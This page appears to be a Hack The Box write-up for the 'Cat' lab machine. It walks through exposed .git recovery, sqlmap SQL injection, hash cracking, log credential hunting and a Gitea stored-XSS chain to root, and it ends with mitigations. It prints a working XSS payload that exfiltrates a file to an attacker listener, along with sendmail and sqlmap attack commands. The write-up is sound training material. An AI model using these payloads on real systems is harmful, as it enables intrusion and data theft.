qxcqrV8G+H/HOr+E9R1C48P38+mtfKYiFJ/1ec4rAHBLcMT/E4yaCxK4zX61k/DuFyqhKl8alvfY+FzHOa2PqRqr3OXZLcmvb271C7mnvLhrq4kOZLiVtxH0qD8c+9KecZA49qK+nhCNOKjBWS7bHz7nKbcpPfvuFFFFWIKKKKACiiigD/9k=" alt="Cat machine avatar"></div>
+        <div>
+          <p class="hero-k">Hack The Box // Machine write-up</p>
+          <h1>Cat<span>.</span></h1>
+          <p class="hero-sub">Medium Linux machine, exposed source to root, written as a clean command log by <strong>Svfear</strong>.</p>
+        </div>
+      </div>
+      <div class="hero-stats">
+        <div class="stat"><b>Linux</b><i>OS</i></div>
+        <div class="stat hot"><b>Medium</b><i>Difficulty</i></div>
+        <div class="stat"><b>#3430</b><i>Machine rank</i></div>
+        <div class="stat"><b>845 XP</b><i>Earned</i></div>
+        <div class="stat"><b>16 Apr 2025</b><i>Pwned</i></div>
+        <div class="stat"><b>Retired</b><i>Status</i></div>
+      </div>
+    </section>
+    <section class="card" aria-label="Key takeaways">
+      <h2 style="margin-top:0">Key takeaways</h2>
+      <ul class="take">
+        <li><strong>Full chain, source leak to root.</strong> An exposed .git repository feeds a white-box audit; SQL injection and log enumeration move through two users, and a local Gitea XSS ends at root.</li>
+        <li><strong>Relevant to real work.</strong> Exposed VCS metadata, non-parameterized queries, missing HttpOnly flags, installer logs holding cleartext credentials and outdated internal services are everyday findings.</li>
+        <li><strong>Clean reporting.</strong> The write-up keeps every flag and cracked password masked and documents the path step by step as a reproducible log.</li>
+      </ul>
+      <div class="chips"><span>Git exposure</span><span>White-box audit</span><span>SQLite SQLi</span><span>Stored XSS</span><span>Gitea 1.22.0</span><span>Log enumeration</span><span>Credential reuse</span><span>Linux privilege escalation</span></div>
+    </section>
+    <div class="card">
+      <nav class="toc"><a href="#s1">1. Reconnaissance</a><a href="#s2">2. Source Recovery</a><a href="#s3">3. Initial Foothold</a><a href="#s4">4. Lateral Movement</a><a href="#s5">5. Privilege Escalation</a><a href="#s6">Summary</a><a href="#achievement">Achievement</a><a href="#references">References</a></nav>
+      <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: Cat is a Medium-rated Linux machine on Hack The Box (released 1 Feb 2025, now retired). Source recovery, SQL injection, log enumeration and a local Gitea XSS chain to root are documented below. Flags are redacted.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: web enumeration, source-code auditing, SQL injection against SQLite, password cracking, log analysis, stored XSS exploitation, SSH port forwarding, Linux privilege escalation.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;"><strong>Proof of work:</strong> solved 16 Apr 2025, machine rank #3430, 845 XP, retired machine. See <a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">my Hack The Box profile</a>.</div>
+    </div>
+        <div class="sv-graph" aria-label="Attack path graph">
+    <div class="sv-graph-head"><span>Attack path</span><span class="sv-brand">SVFEAR // CHAIN</span></div>
+    <pre class="sv-ascii">[cat.htb] <span class="dim">:22 ssh &middot; :80 apache 2.4.41</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">nmap + feroxbuster &rarr; /uploads, /.git</span>
+        <span class="e">|</span>  <span class="cmd">$ nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan</span>
+        <span class="e">|</span>  <span class="cmd">$ feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</span>
+        <span class="e">v</span>
+    {/.git} <span class="dim">exposed repo in web root</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">git-dumper + GitTools extractor</span>
+        <span class="e">|</span>  <span class="cmd">$ git-dumper http://cat.htb/.git/ loot/git-dumped/</span>
+        <span class="e">|</span>  <span class="cmd">$ extractor.sh loot/git-dumped/ loot/file_dump_git</span>
+        <span class="e">v</span>
+    {source audit} <span class="dim">stored XSS &middot; SQLite SQLi</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">sqlmap &rarr; users table</span>
+        <span class="e">|</span>  <span class="cmd">$ sqlmap -r sqli-request --dbms=sqlite --batch -T users --dump</span>
+        <span class="e">v</span>
+    {users table} <span class="dim">MD5 hashes</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">hashcat -m 0 &rarr; rosa password</span>
+        <span class="e">|</span>  <span class="cmd">$ hashcat loot/hashes_sqli /usr/share/wordlists/rockyou.txt -m 0 --username</span>
+        <span class="e">v</span>
+    (rosa) <span class="dim">ssh &middot; user.txt &middot; adm group</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">/var/log enumeration &rarr; cleartext creds</span>
+        <span class="e">|</span>  <span class="cmd">$ ssh rosa@cat.htb</span>
+        <span class="e">|</span>  <span class="cmd">$ grep "password" -ri /var/log</span>
+        <span class="e">v</span>
+    (axel) <span class="dim">su / ssh</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">Gitea 1.22.0 on 127.0.0.1:3000</span>
+        <span class="e">|</span>  <span class="cmd">$ su - axel</span>
+        <span class="e">|</span>  <span class="cmd">$ ssh -L 1337:localhost:3000 rosa@cat.htb</span>
+        <span class="e">v</span>
+    {Gitea 1.22.0} <span class="dim">local service &middot; EDB-52077</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">stored XSS + sendmail to jobert@cat.htb</span>
+        <span class="e">|</span>  <span class="cmd">$ sendmail jobert@cat.htb &lt; /tmp/mail</span>
+        <span class="e">v</span>
+    {index.php} <span class="dim">exfiltrated to listener :4242</span>
+        <span class="e">|</span>
+        <span class="e">|</span>  <span class="e">credentials reused for root</span>
+        <span class="e">|</span>  <span class="cmd">$ su - root</span>
+        <span class="e">v</span>
+    (root) <span class="dim">root.txt</span></pre>
+    <div class="sv-stack"><div class="sv-node">[cat.htb]<span class="dim">:22 ssh &middot; :80 apache 2.4.41</span></div>
+    <div class="sv-edge">nmap + feroxbuster &rarr; /uploads, /.git</div>
+    <span class="sv-cmd">$ nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan</span>
+    <span class="sv-cmd">$ feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</span>
+    <div class="sv-node">{/.git}<span class="dim">exposed repo in web root</span></div>
+    <div class="sv-edge">git-dumper + GitTools extractor</div>
+    <span class="sv-cmd">$ git-dumper http://cat.htb/.git/ loot/git-dumped/</span>
+    <span class="sv-cmd">$ extractor.sh loot/git-dumped/ loot/file_dump_git</span>
+    <div class="sv-node">{source audit}<span class="dim">stored XSS &middot; SQLite SQLi</span></div>
+    <div class="sv-edge">sqlmap &rarr; users table</div>
+    <span class="sv-cmd">$ sqlmap -r sqli-request --dbms=sqlite --batch -T users --dump</span>
+    <div class="sv-node">{users table}<span class="dim">MD5 hashes</span></div>
+    <div class="sv-edge">hashcat -m 0 &rarr; rosa password</div>
+    <span class="sv-cmd">$ hashcat loot/hashes_sqli /usr/share/wordlists/rockyou.txt -m 0 --username</span>
+    <div class="sv-node">(rosa)<span class="dim">ssh &middot; user.txt &middot; adm group</span></div>
+    <div class="sv-edge">/var/log enumeration &rarr; cleartext creds</div>
+    <span class="sv-cmd">$ ssh rosa@cat.htb</span>
+    <span class="sv-cmd">$ grep "password" -ri /var/log</span>
+    <div class="sv-node">(axel)<span class="dim">su / ssh</span></div>
+    <div class="sv-edge">Gitea 1.22.0 on 127.0.0.1:3000</div>
+    <span class="sv-cmd">$ su - axel</span>
+    <span class="sv-cmd">$ ssh -L 1337:localhost:3000 rosa@cat.htb</span>
+    <div class="sv-node">{Gitea 1.22.0}<span class="dim">local service &middot; EDB-52077</span></div>
+    <div class="sv-edge">stored XSS + sendmail to jobert@cat.htb</div>
+    <span class="sv-cmd">$ sendmail jobert@cat.htb &lt; /tmp/mail</span>
+    <div class="sv-node">{index.php}<span class="dim">exfiltrated to listener :4242</span></div>
+    <div class="sv-edge">credentials reused for root</div>
+    <span class="sv-cmd">$ su - root</span>
+    <div class="sv-node">(root)<span class="dim">root.txt</span></div></div>
+    <div class="sv-legend">[host / service] &nbsp; {app / data} &nbsp; (account)</div>
+    <div class="sv-d"><div class="sv-dn">01</div><div class="sv-dt"><code>nmap</code> full scan (SSH 22, Apache 2.4.41 on 80) and <code>feroxbuster</code> find <code>/uploads</code> and an exposed <code>/.git</code> directory in the web root.</div></div><div class="sv-d"><div class="sv-dn">02</div><div class="sv-dt"><code>git-dumper</code> + GitTools <code>extractor.sh</code> recover the application source; the audit finds stored XSS (cookies without HttpOnly) and one non-parameterized SQLite query.</div></div><div class="sv-d"><div class="sv-dn">03</div><div class="sv-dt"><code>sqlmap</code> dumps the <code>users</code> table over the SQLite injection; <code>hashcat -m 0</code> cracks the MD5 hash for <code>rosa</code> &rarr; SSH and <code>user.txt</code>.</div></div><div class="sv-d"><div class="sv-dn">04</div><div class="sv-dt"><code>rosa</code> is in the <code>adm</code> group; <code>grep</code> over <code>/var/log</code> surfaces a cleartext password reused by <code>axel</code>.</div></div><div class="sv-d"><div class="sv-dn">05</div><div class="sv-dt">SSH local forward (<code>-L 1337:localhost:3000</code>) reaches the internal Gitea 1.22.0; a stored XSS payload (EDB-52077) in a repo description plus <code>sendmail</code> to <code>jobert@cat.htb</code> exfiltrates <code>administrator/Employee-management/index.php</code> to a listener on :4242.</div></div><div class="sv-d"><div class="sv-dn">06</div><div class="sv-dt">Credentials recovered from <code>index.php</code> are reused for the root account &rarr; <code>root.txt</code>.</div></div>
+    </div>
+    <div class="card draft-content">
+<p><strong>TL;DR</strong></p>
+<p>Reconnaissance &amp; port/web fuzzing (<code>cat.htb</code>) → Exposed <code>.git</code> repository extraction → White-box code audit revealing stored XSS &amp; SQLite SQL injection → Dumping &amp; cracking user password hashes (<code>rosa</code>) → <code>/var/log</code> enumeration (<code>adm</code> group) yielding credentials for <code>axel</code> → Local Gitea <code>1.22.0</code> XSS/CSRF exfiltration via <code>sendmail</code> (<code>jobert@cat.htb</code>) → Credential reuse to <code>root</code>.</p>
+<hr />
+    </div>
+    <section id="s1" class="card">
+      <h2>1. Reconnaissance &amp; initial enumeration</h2>
+      <div class="draft-content">
+<h3>Target: cat.htb</h3>
+<p>(&lt;TARGET_IP&gt;)</p>
+<h3>Port &amp; Service Discovery</h3>
+<p>We start with initial TCP and UDP scans against the target to map open ports, running services, and banners:</p>
+<pre class="term"><code><span class="p">$</span> mkdir -p scans loot shares
+<span class="p">$</span> nmap -A &lt;TARGET_IP&gt; -vvv -oA scans/first_scan
+<span class="p">$</span> nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan
+<span class="p">$</span> nmap -sU -A &lt;TARGET_IP&gt; --top-port 100 -vvv -oA scans/first_scan_udp</code></pre>
+<p>The scan identifies 22/tcp (SSH) and 80/tcp (Apache httpd 2.4.41 on Ubuntu), with HTTP redirecting to http://cat.htb/. We add cat.htb to /etc/hosts:</p>
+<pre class="term"><code><span class="p">$</span> echo "&lt;TARGET_IP&gt; cat.htb" | sudo tee -a /etc/hosts</code></pre>
+<h3>Web Application &amp; Directory Enumeration</h3>
+<p>Browsing cat.htb shows a contest site where users can register via /join.php and submit cat images (alongside existing sample images like /img/cat1.jpg, /img/cat2.png, and /img/cat3.webp). Uploaded files are not immediately visible under the expected image path/naming pattern, so we run directory fuzzing with feroxbuster:</p>
+<pre class="term"><code><span class="p">$</span> feroxbuster -H "Priority: u=0, i" \
+  -H "User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0" \
+  -H "Upgrade-Insecure-Requests: 1" \
+  -H "Accept-Language: en-US,en;q=0.5" \
+  -u '[http://cat.htb/](http://cat.htb/)' \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+  -t 16</code></pre>
+<p>Enumeration uncovers an /uploads directory and an exposed /.git/ directory directly in the web root.</p>
+      </div>
+    </section>
+    <section id="s2" class="card">
+      <h2>2. Source code recovery &amp; white-box analysis</h2>
+      <div class="draft-content">
+<h3>Admin Authorization Checks</h3>
+<p>Privileged actions (such as administrative views and approving/accepting submissions) enforce access checks, making direct account creation under privileged names like axel insufficient on its own.</p>
+<h3>Image Validation &amp; File Handling</h3>
+<p>Contest image uploads check image dimensions/metadata for valid formats (PNG/JPEG/WEBP), preventing direct execution of a raw PHP file uploaded with a non-executable extension or handled outside the web root.</p>
+<h3>Stored XSS &amp; Cookie Flags</h3>
+<p>While most database queries use prepared statements, user-supplied text fields are not properly sanitized on output, and session cookies lack the HttpOnly flag—allowing JavaScript to read session cookies if an administrator views a malicious submission.</p>
+<h3>Non-Parameterized SQL Query</h3>
+<p>One database query concatenates user input directly rather than using a prepared statement, creating an SQL injection vector against the SQLite database.</p>
+      </div>
+    </section>
+    <section id="s3" class="card">
+      <h2>3. Initial foothold: SQL injection &amp; SSH access (rosa)</h2>
+      <div class="draft-content">
+<h3>Exploiting the SQLite SQL Injection</h3>
+<p>Saving the vulnerable HTTP request to sqli-request and placing an injection marker (*) on the vulnerable parameter, we run sqlmap targeting the SQLite backend:</p>
+<pre class="term"><code><span class="p">$</span> sqlmap -r sqli-request --dbms=sqlite --level 5 --risk 3 --batch
+<span class="p">$</span> sqlmap -r sqli-request --dbms=sqlite --batch --tables
+<span class="p">$</span> sqlmap -r sqli-request --dbms=sqlite --batch -T users --dump</code></pre>
+<h3>Cracking Hashes &amp; Accessing rosa</h3>
+<p>Extracting the username:hash pairs from the dumped users table and cracking the MD5 hashes (-m 0) with hashcat recovers the password for rosa:</p>
+<pre class="term"><code><span class="p">$</span> hashcat loot/hashes_sqli /usr/share/wordlists/rockyou.txt -m 0 --username
+<span class="c"># Cracked: rosa -&gt; ################</span></code></pre>
+<p>(Note: Submitting a stored XSS payload in a cat contest entry with a callback listener can also capture a session cookie when an admin reviews entries, though dumping and cracking credentials from the SQLite database provides a direct path to user access.) Testing rosa's recovered password against SSH succeeds, granting shell access and the user flag:</p>
+<pre class="term"><code><span class="p">$</span> ssh rosa@cat.htb
+<span class="p">$</span> cat ~/user.txt
+<span class="c"># Flag: ################</span></code></pre>
+      </div>
+    </section>
+    <section id="s4" class="card">
+      <h2>4. Lateral movement to axel (/var/log enumeration)</h2>
+      <div class="draft-content">
+
+      </div>
+    </section>
+    <section id="s5" class="card">
+      <h2>5. Privilege escalation to root (Gitea 1.22.0 XSS + sendmail)</h2>
+      <div class="draft-content">
+<h3>Discovering Local Gitea (127.0.0.1:3000) &amp; Mail Context</h3>
+<p>Enumerating axel's account and /var/mail/axel shows mail/workflow references involving jobert@cat.htb and an internal Gitea 1.22.0 service running locally on port 3000.We set up local port forwarding over SSH to reach Gitea from our attacking machine:</p>
+<pre class="term"><code><span class="p">$</span> ssh -L 1337:localhost:3000 rosa@cat.htb</code></pre>
+<p>Logging into Gitea as axel confirms access to the web interface, while private repositories such as administrator/Employee-management are not directly readable by axel.</p>
+<h3>Stored XSS in Repository Description + sendmail Trigger</h3>
+<p>Gitea 1.22.0 is affected by stored XSS in repository descriptions (referenced in EDB-52077). When a user/bot (jobert@cat.htb) visits a crafted repository link sent via sendmail, JavaScript executes in their browser session and can fetch internal resources from http://localhost:3000/administrator/Employee-management/... and exfiltrate them to our listener. Start a listener on the attacker machine (nc -nlvp 4242) and create a repository under axel with an XSS payload in the description targeting files in administrator/Employee-management (such as README.md, file listings, or index.php):</p>
+<pre class="term"><code>&lt;a href='javascript:fetch("http://localhost:3000/administrator/Employee-management/raw/branch/main/index.php").then(r=&gt;r.text()).then(data=&gt;fetch("http://&lt;ATTACKER_IP&gt;:4242/?d="+encodeURIComponent(btoa(unescape(encodeURIComponent(data))))));'&gt;42&lt;/a&gt;</code></pre>
+<p>Send a mail containing the repository URL to jobert@cat.htb via sendmail:</p>
+<pre class="term"><code><span class="p">$</span> echo -e "Subject: 42\n\nhttp://localhost:3000/axel/test" &gt; /tmp/mail
+<span class="p">$</span> sendmail jobert@cat.htb &lt; /tmp/mail</code></pre>
+<h3>Exfiltrating index.php &amp; Escalating to root</h3>
+<p>When the link is visited, the listener receives the Base64-encoded response. Decoding the exfiltrated index.php source code exposes credentials that are reused for the root account, allowing us to switch to root and read root.txt:</p>
+<pre class="term"><code><span class="c"># Decode received `d` parameter locally to inspect index.php</span>
+su - root
+cat /root/root.txt
+<span class="c"># Flag: ################</span></code></pre>
+      </div>
+    </section>
+    <section id="s6" class="card">
+      <h2>6. Summary of key commands &amp; steps</h2>
+      <div class="draft-content">
+<table class="sv-table"><thead><tr><th>Phase</th><th>Command / technique</th><th>Outcome</th></tr></thead><tbody>
+<tr><td>Port &amp; Web Scan</td><td><code>nmap -A ..., feroxbuster on http://cat.htb/</code></td><td>Found /uploads and exposed /.git/</td></tr>
+<tr><td>Repo Extraction</td><td><code>git-dumper + GitTools extractor.sh</code></td><td>Recovered app source code for audit</td></tr>
+<tr><td>SQLi &amp; Cracking</td><td><code>sqlmap -r sqli-request --dbms=sqlite ... + hashcat -m 0</code></td><td>Dumped users table &amp; cracked rosa password</td></tr>
+<tr><td>Log Enumeration</td><td><code>grep "password" -ri /var/log (adm group)</code></td><td>Found cleartext password reused by axel</td></tr>
+<tr><td>Gitea XSS &amp; root</td><td><code>ssh -L 1337:localhost:3000 + Gitea XSS + sendmail</code></td><td>Exfiltrated index.php &amp; escalated to root</td></tr>
+</tbody></table>
+      </div>
+    </section>
+    <section id="s7" class="card">
+      <h2>7. Mitigations &amp; lessons learned</h2>
+      <div class="draft-content">
+<ul><li><strong>Prevent Source &amp; Metadata Exposure.</strong> Block access to .git directories and exclude version-control metadata and sensitive installer/log artifacts from accessible locations.</li><li><strong>Use Parameterized Queries &amp; Output Encoding.</strong> Always use prepared statements for SQL queries (including SQLite), sanitize/encode user content on render, and set HttpOnly and SameSite flags on session cookies.</li><li><strong>Patch Services &amp; Eliminate Password Reuse.</strong> Upgrade Gitea beyond 1.22.0 to fix stored XSS flaws, restrict internal services/mail workflows appropriately, and enforce unique passwords across users, applications, and root.</li></ul>
+      </div>
+    </section>
+    <section id="achievement" class="card">
+      <h2>Achievement</h2>
+      <div class="ach" style="display:block">
+        <a class="ach-card" href="https://labs.hackthebox.com/achievement/machine/168485/646" rel="noopener"><img src="data:image/jpeg;base64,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